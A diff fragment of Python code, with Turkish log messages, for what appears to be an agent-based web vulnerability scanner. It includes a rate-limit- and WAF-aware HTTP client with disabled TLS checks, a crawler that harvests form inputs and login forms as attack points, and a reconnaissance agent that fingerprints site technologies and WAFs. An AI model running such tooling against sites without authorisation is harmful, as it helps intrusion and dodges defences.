+                        with self.bus._lock:
+                            _mi=getattr(self.bus,"min_interval",0.0)
+                            _mi=min(3.0, max(0.5, _mi*1.6 if _mi else 0.5))
+                            self.bus.min_interval=_mi
+                            self.bus._throttle=min(2.0,self.bus._throttle+0.5)
+                            _cd=2.0 if r.status_code==429 else 5.0
+                            self.bus._cool_until=max(getattr(self.bus,"_cool_until",0.0), time.time()+_cd)
+                            if not getattr(self.bus,"_adapt_warned",False):
+                                self.bus._adapt_warned=True
+                                try: self.bus.log("  [adapt] rate-limit/WAF algilandi -> yavasliyor (min_interval=%.2fs)"%_mi)
+                                except Exception: pass
+                        if attempt<2:
+                            ra=r.headers.get("Retry-After")
+                            try: wait=float(ra)
+                            except Exception: wait=max(_cd,2*(attempt+1))
+                            time.sleep(min(wait,15)); continue
+                    else:
+                        with self.bus._lock:
+                            self.bus._throttle=max(0.0,self.bus._throttle*0.98)
+                            if getattr(self.bus,"min_interval",0.0)>0:
+                                self.bus.min_interval=max(0.0,self.bus.min_interval*0.98)
+                            self.bus._err_streak=0
+                    return Resp(r.status_code,r.text,{k.lower():v for k,v in r.headers.items()},r.url,list(r.cookies))
+                except Exception as e:
+                    with self.bus._req_lock:
+                        self._fail+=1
+                        if self._fail>=3: self.use_urllib=True
+                    try:
+                        with self.bus._lock:
+                            _es=getattr(self.bus,"_err_streak",0)+1
+                            self.bus._err_streak=_es
+                            if _es>=3:
+                                self.bus._err_streak=0
+                                _mi=min(3.0,max(0.8,getattr(self.bus,"min_interval",0.0)*1.5))
+                                self.bus.min_interval=_mi
+                                self.bus._cool_until=time.time()+5
+                                if not getattr(self.bus,"_adapt_warned2",False):
+                                    self.bus._adapt_warned2=True
+                                    try: self.bus.log("  [adapt] ardisik hata -> yavasliyor (min_interval=%.2fs)"%_mi)
+                                    except Exception: pass
+                    except Exception: pass
+                    self.bus.log_error("requests",e)
+                    return self._urllib(url,method,params,data,hdrs,allow_redirects,timeout)
+        return self._urllib(url,method,params,data,hdrs,allow_redirects,timeout)
+    def _urllib(self,url,method="GET",params=None,data=None,headers=None,allow_redirects=True,timeout=None):
+        timeout=timeout or self.timeout
+        if params:
+            sp=urlsplit(url); q=(sp.query+"&" if sp.query else "")+urllib.parse.urlencode(params)
+            url=urlunsplit((sp.scheme,sp.netloc,sp.path,q,sp.fragment))
+        body=None; hdr=dict(headers or {"User-Agent":random.choice(UAS)})
+        if data is not None:
+            body=data.encode() if isinstance(data,str) else urllib.parse.urlencode(data).encode()
+            hdr.setdefault("Content-Type","application/x-www-form-urlencoded")
+        req=urllib.request.Request(url,data=body,headers=hdr,method=method)
+        ctx=ssl.create_default_context(); ctx.check_hostname=False; ctx.verify_mode=ssl.CERT_NONE
+        handlers=[]
+        if self.proxies: handlers.append(urllib.request.ProxyHandler(self.proxies))
+        if not allow_redirects: handlers.append(_NoRedirect)
+        handlers.append(urllib.request.HTTPSHandler(context=ctx))
+        opener=urllib.request.build_opener(*handlers)
+        try:
+            resp=opener.open(req,timeout=timeout)
+            if resp.status==429:
+                time.sleep(2)
+                try: resp=opener.open(req,timeout=timeout)
+                except Exception: pass
+            raw=resp.read()
+            enc=(resp.headers.get("Content-Encoding","") or "").lower()
+            if "gzip" in enc:
+                try: raw=gzip.decompress(raw)
+                except Exception: pass
+            elif "br" in enc:
+                try:
+                    import brotli; raw=brotli.decompress(raw)
+                except Exception: pass
+            return Resp(resp.status,raw.decode("utf-8","ignore"),{k.lower():v for k,v in resp.headers.items()},url)
+        except urllib.error.HTTPError as e:
+            try: raw=e.read(); enc=(e.headers.get("Content-Encoding","") or "").lower()
+            except Exception: raw=b""; enc=""
+            if "gzip" in enc:
+                try: raw=gzip.decompress(raw)
+                except Exception: pass
+            return Resp(e.code,raw.decode("utf-8","ignore"),{k.lower():v for k,v in e.headers.items()},url)
+        except Exception as e:
+            self.bus.log_error("urllib",e); return None
+
+class LinkFormParser(HTMLParser):
+    def __init__(self):
+        super().__init__(); self.links=set(); self.forms=[]; self._cur=None
+    def handle_starttag(self,tag,attrs):
+        d=dict(attrs)
+        if tag=="a" and d.get("href"): self.links.add(d["href"])
+        elif tag=="form": self._cur={"action":d.get("action",""),"method":(d.get("method") or "get").lower(),"inputs":[]}
+        elif tag in ("input","textarea","select") and self._cur is not None and d.get("name"):
+            self._cur["inputs"].append({"name":d["name"],"type":(d.get("type") or "text").lower(),"value":d.get("value","")})
+    def handle_endtag(self,tag):
+        if tag=="form" and self._cur is not None: self.forms.append(self._cur); self._cur=None
+def parse_html(bus,page_url,htmltext):
+    p=LinkFormParser()
+    try: p.feed(htmltext)
+    except Exception: pass
+    new=[]
+    for href in p.links:
+        full=urljoin(page_url,href)
+        if urlparse(full).netloc!=bus.host or not bus.in_scope(full): continue
+        if full not in bus.links: bus.add_link(full); new.append(full)
+        sp=urlsplit(full)
+        if sp.query:
+            data=dict(parse_qsl(sp.query,keep_blank_values=True))
+            if data: bus.add_point(urlunsplit((sp.scheme,sp.netloc,sp.path,"","")),"GET",data)
+    for form in p.forms:
+        action=urljoin(page_url,form["action"] or page_url)
+        if urlparse(action).netloc!=bus.host or not bus.in_scope(action): continue
+        data={}; pw=None; user=None
+        for inp in form["inputs"]:
+            val=inp["value"] if inp["type"] in ("hidden","submit","button") else "test"
+            data[inp["name"]]=val
+            if inp["type"]=="password" and not pw: pw=inp["name"]
+            if inp["type"] in ("text","email") and not user: user=inp["name"]
+        if not data: continue
+        ep=urlunsplit(urlsplit(action)[:3]+("",""))
+        method=form["method"].upper() if form["method"] in ("get","post") else "GET"
+        bus.add_point(ep,method,data)
+        if pw: bus.login_forms.append({"url":ep,"method":method,"data":data,"user":user,"pw":pw})
+    return new
+def extract_js(bus,page_url,text):
+    for m in re.findall(r"[\"'`](/[A-Za-z0-9_\-./?=&%]+)[\"'`]",text):
+        full=urljoin(page_url,m)
+        if urlparse(full).netloc!=bus.host or not bus.in_scope(full): continue
+        bus.add_link(full); sp=urlsplit(full)
+        if sp.query:
+            data=dict(parse_qsl(sp.query,keep_blank_values=True))
+            if data: bus.add_point(urlunsplit((sp.scheme,sp.netloc,sp.path,"","")),"GET",data)
+
+class Agent:
+    name="agent"; handles=[]
+    def discover(self,bus,http): pass
+    def exploit(self,cand,bus,http): return False
+    def followup(self,bus,http): pass
+
+class ReconAgent(Agent):
+    name="ReconAgent"
+    def discover(self,bus,http):
+        bus.log(C.BOLD+"\n[A1] ReconAgent"+C.W)
+        try: bus.log(f"  IP: {C.G}{socket.gethostbyname(bus.domain)}{C.W}")
+        except Exception: pass
+        r=http.request(bus.target)
+        if not r: bus.add_finding("Site erisilemedi","Info",bus.target,"Baglanti yok"); return
+        self.tech(bus,r); self.waf(bus,r); self.ports(bus,http); self.subs(bus,http); self.robots(bus,http); self.passive(bus,http,r)
+        if bus.browser and bus.browser.kind:
+            p=f"shot_{bus.host.replace(':','_')}.png"
+            if bus.browser.screenshot(bus.target,p): bus.data["shots"].append(p); bus.log(f"  Screenshot: {p}")
+    def tech(self,bus,r):
+        t=[]
+        if "server" in r.headers: t.append("Server="+r.headers["server"])
+        if "x-powered-by" in r.headers: t.append("X-Powered-By="+r.headers["x-powered-by"])
+        body=r.text.lower()
+        for k,v in {"wp-content":"WordPress","wordpress":"WordPress","drupal":"Drupal","joomla":"Joomla","laravel":"Laravel",
+                    "phpsessid":"PHP","jsessionid":"Java","asp.net":"ASP.NET","__next":"Next.js","ng-version":"Angular","react":"React"}.items():
+            if k in body and v not in t: t.append(v)
+        bus.data["tech"]=t; bus.log(f"  Teknoloji: {', '.join(t) or 'bilinmiyor'}")
+        if "server" in r.headers: bus.add_finding("Server ifsasi","Low",bus.target,r.headers["server"],category="Info")
+    def waf(self,bus,r):
+        blob=(str(r.headers)+" "+r.text[:3000]).lower()
+        for name,s in {"Cloudflare":["cf-ray","cloudflare"],"AWS WAF":["awswaf","x-amzn-requestid"],"Sucuri":["sucuri","x-sucuri-id"],
